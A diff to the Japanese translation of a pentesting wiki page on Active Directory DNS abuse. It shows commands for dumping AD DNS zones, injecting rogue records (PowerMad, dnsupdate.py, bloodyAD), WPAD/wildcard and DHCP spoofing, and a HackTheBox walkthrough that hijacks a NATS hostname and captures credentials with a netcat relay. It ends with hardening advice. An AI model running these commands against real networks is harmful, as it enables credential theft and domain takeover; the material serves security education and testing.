@@ -1,10 +1,10 @@
-# AD DNS レコード
+# <span class="translation-source-anchor" id="ad-dns-records"></span>AD DNSレコード
 
 {{#include ../../banners/hacktricks-training.md}}
 
-デフォルトでは、Active Directory の**すべてのユーザー**が、Domain または Forest の DNS zone 内にある**すべての DNS レコードを enumerate**できます。これは zone transfer と似ており、AD 環境では DNS zone の子オブジェクトを一覧表示できます。
+既定では、Active Directory の**すべてのユーザー**が、ゾーン転送と同様に、ドメインまたはフォレストの DNS ゾーン内の**すべての DNS レコードを列挙**できます（AD 環境では、ユーザーは DNS ゾーンの子オブジェクトを一覧表示できます）。
 
-[**adidnsdump**](https://github.com/dirkjanm/adidnsdump) を使うと、内部ネットワークの recon を目的として、zone 内の**すべての DNS レコードを enumerate**して**エクスポート**できます。<sup>[[4]](#references)</sup>
+ツール[**adidnsdump**](https://github.com/dirkjanm/adidnsdump)を使うと、内部ネットワークの偵察を目的として、ゾーン内の**すべての DNS レコード**を**列挙**し、**エクスポート**できます 内部ネットワークの偵察を目的として。<sup>[[4]](#references)</sup>
 
 ```bash
 git clone https://github.com/dirkjanm/adidnsdump
@@ -23,17 +23,17 @@ adidnsdump -u domain_name\\username ldap://10.10.10.10 --zone _msdcs.domain.loca
 cat records.csv
 ```
 
->  adidnsdump v1.4.0（2025年4月）では、JSON/Greppable（`--json`）出力、マルチスレッドDNS解決、LDAPSへのバインド時のTLS 1.2/1.3サポートが追加されています  
+>  adidnsdump v1.4.0（2025年4月）では、JSON/Greppable（`--json`）出力、マルチスレッド DNS 解決、LDAPS 接続時の TLS 1.2/1.3 対応が追加されました  
 
-詳しくは[https://dirkjanm.io/getting-in-the-zone-dumping-active-directory-dns-with-adidnsdump/](https://dirkjanm.io/getting-in-the-zone-dumping-active-directory-dns-with-adidnsdump/)<sup>[[4]](#references)</sup>
+詳細については[https://dirkjanm.io/getting-in-the-zone-dumping-active-directory-dns-with-adidnsdump/](https://dirkjanm.io/getting-in-the-zone-dumping-active-directory-dns-with-adidnsdump/)<sup>[[4]](#references)</sup>をお読みください
 
 ---
 
-## レコードの作成 / 変更（ADIDNS spoofing）
+## <span class="translation-source-anchor" id="creating--modifying-records-adidns-spoofing"></span>レコードの作成／変更（ADIDNS スプーフィング）
 
-**Authenticated Users**グループには、デフォルトでゾーンのDACLに**Create Child**の権限があるため、任意のドメインアカウント（またはコンピューターアカウント）が追加のレコードを登録できます。これは、トラフィックのハイジャック、NTLM relay coercion、さらにはドメイン全体の侵害に利用できます。
+既定では、**Authenticated Users** グループにゾーンの DACL 上の**Create Child**権限があるため、ドメインアカウント（またはコンピューターアカウント）であれば、誰でも追加のレコードを登録できます。これは、トラフィックの乗っ取り、NTLM リレーの強制、さらにはドメイン全体の侵害に悪用される可能性があります。
 
-### PowerMad / Invoke-DNSUpdate (PowerShell)
+### <span class="translation-source-anchor" id="powermad--invoke-dnsupdate-powershell"></span>PowerMad / Invoke-DNSUpdate（PowerShell）
 
 ```powershell
 Import-Module .\Powermad.ps1
@@ -45,14 +45,14 @@ Invoke-DNSUpdate -DNSType A -DNSName evil -DNSData 10.10.14.37 -Verbose
 Invoke-DNSUpdate -DNSType A -DNSName evil -DNSData 10.10.14.37 -Delete -Verbose
 ```
 
-### Impacket – dnsupdate.py  (Python)
+### <span class="translation-source-anchor" id="impacket--dnsupdatepy--python"></span>Impacket – dnsupdate.py（Python）
 
 ```bash
 # add/replace an A record via secure dynamic-update
 python3 dnsupdate.py -u 'DOMAIN/user:Passw0rd!' -dc-ip 10.10.10.10 -action add -record evil.domain.local -type A -data 10.10.14.37
 ```
 
-*(dnsupdate.py は Impacket ≥0.12.0 に同梱されています)*
+*（dnsupdate.py は Impacket ≥0.12.0 に同梱されています）*
 
 ### BloodyAD
 
@@ -62,29 +62,29 @@ bloodyAD -u DOMAIN\\user -p 'Passw0rd!' --host 10.10.10.10 dns add A evil 10.10.
 
 ---
 
-## 一般的な攻撃プリミティブ
+## <span class="translation-source-anchor" id="common-attack-primitives"></span>一般的な攻撃手法
 
-1. **ワイルドカードレコード** – `*.<zone>` により、AD DNS サーバーを LLMNR/NBNS spoofing に似た、企業全体に応答するサーバーにできます。NTLM hash の取得や、LDAP/SMB への relay に悪用できます。（WINS lookup が無効になっている必要があります。）<sup>[[1]](#references)</sup>    
-2. **WPAD hijack** – `wpad` を追加するか、攻撃者のホストを指す **NS** レコードを追加して Global-Query-Block-List を回避し、アウトバウンド HTTP リクエストを透過的に proxy して認証情報を収集します。Microsoft は wildcard/DNAME による bypass を修正しました（CVE-2018-8320）が、**NS record は現在も機能します**。<sup>[[1]](#references)</sup>    
-3. **古いエントリの乗っ取り** – 以前ワークステーションが使用していた IP address を取得すると、関連する DNS entry は引き続き名前解決されます。DNS に一切触れずに、resource-based constrained delegation や Shadow-Credentials attacks を実行できます。    
-4. **DHCP → DNS spoofing** – Windows DHCP+DNS の既定の構成では、同じ subnet 上の未認証の攻撃者が、dynamic DNS updates を発生させる偽造 DHCP request を送信して、既存の A record（Domain Controller を含む）を上書きできます（Akamai「DDSpoof」、2023年）。これにより Kerberos/LDAP に対する machine-in-the-middle が可能になり、ドメイン全体の乗っ取りにつながる可能性があります。<sup>[[2]](#references)</sup>    
-5. **Certifried (CVE-2022-26923)** – 自分が制御する machine account の `dNSHostName` を変更し、一致する A record を登録してから、その名前の証明書を要求することで DC になりすまします。**Certipy** や **BloodyAD** などのツールで、この一連の手順を完全に自動化できます。  
+1. **ワイルドカードレコード** – `*.<zone>`AD DNS サーバーを、LLMNR/NBNS スプーフィングと同様の、企業全体を対象とする応答サーバーにします。NTLM ハッシュの取得や、LDAP/SMB へのリレーに悪用できます。（WINS ルックアップが無効である必要があります。）<sup>[[1]](#references)</sup>    
+2. **WPAD ハイジャック** – `wpad`を追加する（または攻撃者のホストを指す**NS**レコードを追加して Global-Query-Block-List を回避する）ことで、外向きの HTTP リクエストを透過的にプロキシし、認証情報を収集します。Microsoft はワイルドカード／DNAME の回避手法にパッチを適用しました（CVE-2018-8320）が、**NS レコードは今も有効です**。<sup>[[1]](#references)</sup>    
+3. **古いエントリの乗っ取り** – 以前ワークステーションに割り当てられていた IP アドレスを取得すると、関連する DNS エントリは引き続き名前解決されます。これにより、DNS に一切触れることなく、リソースベースの制約付き委任や Shadow Credentials 攻撃が可能になります。    
+4. **DHCP → DNS スプーフィング** – 既定の Windows DHCP+DNS 構成では、同じサブネット上の未認証の攻撃者が、動的 DNS 更新を発生させる偽造 DHCP リクエストを送信することで、既存の A レコード（ドメインコントローラーを含む）を上書きできます（Akamai「DDSpoof」、2023年）。これにより Kerberos/LDAP に対する中間者攻撃が可能になり、ドメイン全体の乗っ取りにつながるおそれがあります。<sup>[[2]](#references)</sup>    
+5. **Certifried（CVE-2022-26923）** – 自分が制御するマシンアカウントの`dNSHostName`を変更し、一致する A レコードを登録してから、その名前の証明書を要求し、DC になりすまします。**Certipy**や**BloodyAD**などのツールを使えば、一連の処理を完全に自動化できます。  
 
-[serialized target information](../ntlm/README.md#ntlm--kerberos-reflection-via-serialized-spns-cve-2025-33073) を含む AD DNS record は、条件付き relay chain の一部となる可能性があります。これには、呼び出し元が record の作成権限を持つこと、対象コンピューターにその名前への認証を行わせる coercion path があること、そして認証結果を受け入れる relay 先があることが必要です。接続先の protocol は個別に評価してください。受信接続で SMB signing が有効であっても、それだけでは HTTPS WinRM の接続先が relay を受け入れるかどうかは判断できません。Patch level、名前の処理方法、Extended Protection、サービス構成によって結果が変わる場合があります。
+[シリアル化されたターゲット情報](../ntlm/README.md#ntlm--kerberos-reflection-via-serialized-spns-cve-2025-33073)を含む AD DNS レコードは、条件付きリレーチェーンの一部となる可能性があります。実行者にはレコード作成権限に加え、ターゲットコンピューターにその名前宛ての認証を行わせる強制手段と、その認証を受け入れるリレー先が必要です。リレー先のプロトコルは個別に評価してください。受信接続で SMB 署名が有効であっても、それだけでは HTTPS の WinRM 接続先がリレーを受け入れるかどうかは判断できません。パッチレベル、名前の処理方法、Extended Protection、サービス構成によって、結果は変わることがあります。
 
 ---
 
-### 古い動的レコードを介した内部サービスの乗っ取り（NATS の事例）
+### <span class="translation-source-anchor" id="internal-service-hijacking-via-stale-dynamic-records-nats-case-study"></span>古い動的レコードを介した内部サービスの乗っ取り（NATS の事例研究）
 
-Dynamic update がすべての認証済みユーザーに許可されている場合、**登録解除されたサービス名を再取得し、攻撃者のインフラを指すように設定できます**。Mirage HTB の DC では、DNS scavenging 後もホスト名 `nats-svc.mirage.htb` が公開されていたため、低権限ユーザーなら誰でも次のことができました。<sup>[[3]](#references)</sup>
+動的更新がすべての認証済みユーザーに許可されたままだと、**登録解除されたサービス名を再取得し、攻撃者のインフラを指すように設定できます**。Mirage HTB DCでは、DNSのスカベンジング後にホスト名 `nats-svc.mirage.htb` が公開されていたため、低権限ユーザーでも次のことが可能でした。<sup>[[3]](#references)</sup>
 
-1. `dig` で**レコードが存在しないことを確認**し、SOA を調べます:
+1. **レコードが存在しないことを確認し**、`dig` で SOA を調べます。:
 
 ```bash
 dig @dc01.mirage.htb nats-svc.mirage.htb
 ```
 
-2. **自分が制御する外部/VPNインターフェースを指すレコードを再作成する**:
+2. **レコードを再作成し**、自分が制御する外部/VPN インターフェースを向くようにします。:
 
 ```bash
 nsupdate
@@ -93,36 +93,36 @@ nsupdate
 > send
 ```
 
-3. **plaintext serviceをなりすます**。NATSクライアントは認証情報を送信する前に`INFO { ... }`バナーを1つ受け取ることを想定しているため、実際のbrokerから正規のバナーをコピーするだけで秘密情報を収集できます。
+3. **平文のサービスになりすまします**。NATS クライアントは認証情報を送信する前に `INFO { ... }` バナーを1つ受け取ることを想定しているため、実際のブローカーから正規のバナーをコピーするだけで、シークレットを収集できます。:
 
 ```bash
 # Capture a single INFO line from the real service and replay it to victims
 nc 10.10.11.78 4222 | head -1 | nc -lnvp 4222
 ```
 
-Hijacked された名前を解決するクライアントは、その JSON `CONNECT` フレーム（`"user"`/`"pass"`を含む）を直ちに listener に leak します。攻撃者ホストで公式の `nats-server -V` バイナリを実行する、ログの redaction を無効にする、または単に Wireshark でセッションを sniff するだけで、TLS が任意だったため、同じ平文の認証情報を取得できます。
+乗っ取られた名前を解決するクライアントは、JSON の `CONNECT` フレーム（`"user"`/`"pass"` を含む）をただちにリスナーへ漏らします。攻撃者ホストで公式の `nats-server -V` バイナリを実行する、ログの秘匿化を無効にする、あるいは Wireshark でセッションを盗聴するだけで、同じ平文の認証情報が得られます。TLS は必須ではなかったためです。
 
-4. **取得した creds で Pivot** – Mirage では、盗んだ NATS アカウントから JetStream にアクセスでき、再利用可能な AD のユーザー名／パスワードを含む過去の認証イベントが明らかになりました。
+4. **取得した認証情報を使って侵入を広げます** – Mirageでは、盗んだ NATS アカウントで JetStream にアクセスでき、再利用可能な AD のユーザー名/パスワードを含む過去の認証イベントを閲覧できました。
 
-このパターンは、セキュリティ保護されていない TCP handshake に依存する AD 統合サービス（HTTP API、RPC、MQTT など）すべてに当てはまります。DNS レコードが hijack されると、攻撃者がサービスそのものになります。
-broker 側の列挙と retained-message の手順については、[NATS / JetStream pentesting](../../network-services-pentesting/4222-pentesting-nats.md) を参照してください。
+この手法は、保護されていない TCP ハンドシェイクに依存する、AD と統合されたあらゆるサービス（HTTP API、RPC、MQTT など）に当てはまります。DNS レコードが乗っ取られると、攻撃者がサービスそのものになります。
+ブローカー側の列挙と保持メッセージのワークフローについては、[NATS / JetStream のペンテスト](../../network-services-pentesting/4222-pentesting-nats.md)を参照してください。
 
 ---
 
-## Detection & hardening
+## <span class="translation-source-anchor" id="detection--hardening"></span>検知と強化
 
-* 機密性の高いゾーンでは、**Authenticated Users** から *Create all child objects* 権限を剥奪し、DHCP が使用する専用アカウントに動的更新を委任します。
-* 動的更新が必要な場合は、ゾーンを **Secure-only** に設定し、DHCP で **Name Protection** を有効にします。これにより、自身のレコードを上書きできるのは所有者のコンピューターオブジェクトだけになります。
+* 機密性の高いゾーンでは、**認証されたユーザー**に*すべての子オブジェクトの作成*権限を与えず、DHCP が使用する専用アカウントに動的更新を委任します。
+* 動的更新が必要な場合は、ゾーンを **Secure-only** に設定し、DHCP で **Name Protection** を有効にして、所有者であるコンピューターオブジェクトのみが自身のレコードを上書きできるようにします。
 * DNS Server のイベント ID 257/252（動的更新）、770（ゾーン転送）、および `CN=MicrosoftDNS,DC=DomainDnsZones` への LDAP 書き込みを監視します。
-* 悪意のある名前（`wpad`、`isatap`、`*`）を、意図的に無害なレコードまたは Global Query Block List でブロックします。
-* DNS サーバーにパッチを適用します。たとえば、RCE の脆弱性 CVE-2024-26224 および CVE-2024-26231 は **CVSS 9.8** に達し、Domain Controller に対してリモートから悪用可能です。  
+* 危険な名前（`wpad`、`isatap`、`*`）を、意図的に無害なレコードまたは Global Query Block List でブロックします。
+* DNS サーバーにパッチを適用した状態に保ちます。たとえば、RCE 脆弱性 CVE-2024-26224 および CVE-2024-26231 は **CVSS 9.8** に達し、ドメインコントローラーに対してリモートから悪用できます。  
 
 
 
 ## <span class="translation-source-anchor" id="references"></span>参考資料
 
-- [1] [ADIDNS 再訪 - WPAD、GQBL など](https://www.netspi.com/blog/technical-blog/network-pentesting/adidns-revisited/) (2018, still the de-facto reference for wildcard/WPAD attacks)
-- [2] [DHCP DNS 動的更新の悪用による DNS レコードの spoofing](https://www.akamai.com/blog/security-research/spoofing-dns-by-abusing-dhcp) (Dec 2023)
-- [3] [HackTheBox Mirage: NFS の leak、Dynamic DNS の悪用、NATS 認証情報の窃取、JetStream の秘密情報、Kerberoasting の連鎖](https://0xdf.gitlab.io/2025/11/22/htb-mirage.html)
-- [4] [ゾーンに侵入する: adidnsdump を使用した Active Directory DNS の dump](https://dirkjanm.io/getting-in-the-zone-dumping-active-directory-dns-with-adidnsdump/)
+- [1] [ADIDNS再考 - WPAD、GQBL、その他](https://www.netspi.com/blog/technical-blog/network-pentesting/adidns-revisited/)（2018年、ワイルドカード/WPAD攻撃に関する今なお定番の参考資料）
+- [2] [DHCP DNS動的更新の悪用によるDNSレコードの偽装](https://www.akamai.com/blog/security-research/spoofing-dns-by-abusing-dhcp)（2023年12月）
+- [3] [HackTheBox Mirage: NFSの情報漏えい、動的DNSの悪用、NATS認証情報の窃取、JetStreamのシークレット、Kerberoastingを連鎖させる](https://0xdf.gitlab.io/2025/11/22/htb-mirage.html)
+- [4] [ゾーンを探る: adidnsdumpを使ったActive Directory DNSのダンプ](https://dirkjanm.io/getting-in-the-zone-dumping-active-directory-dns-with-adidnsdump/)
 {{#include ../../banners/hacktricks-training.md}}
